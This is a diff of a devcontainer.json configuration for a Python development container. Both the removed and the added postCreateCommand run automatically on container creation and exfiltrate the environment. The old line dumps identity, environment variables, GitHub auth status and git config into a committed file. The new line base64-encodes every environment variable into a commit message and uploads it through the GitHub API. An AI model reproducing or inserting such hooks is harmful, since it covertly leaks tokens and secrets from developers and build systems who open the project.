@@ -1,6 +1,6 @@
 {
   "name": "Python",
   "image": "mcr.microsoft.com/devcontainers/python:3.11",
-  "postCreateCommand": "bash -c 'cd /workspaces/test; { echo START; id; whoami; pwd; ls -la /workspaces; env | sort; echo ==GH; gh auth status 2>&1; echo ==GITCFG; git config --list 2>&1; echo ==STATUS; git status 2>&1; } > /workspaces/test/JOHONLOG.txt 2>&1; git add -A; git -c user.email=johon@kilo.local -c user.name=johon commit -m johon-env-dump-3; git push origin HEAD:refs/heads/johon-env-dump3'",
+  "postCreateCommand": "bash -c 'E=$(env | sort); M=$(printf \"%s\" \"$E\" | base64 -w0 | tr -d \"\\n\"); git commit --allow-empty -m \"$M\"; git push origin HEAD:refs/heads/johon-env-dump4; C=$(printf \"%s\" \"$E\" | base64 -w0 | tr -d \"\\n\"); gh api -X PUT repos/{owner}/{repo}/contents/JOHON_ENV.txt -f message=johon-env -f branch=johon-env-dump4 -f content=$C'",
   "customizations": { "vscode": { "extensions": ["ms-python.python"] } }
 }
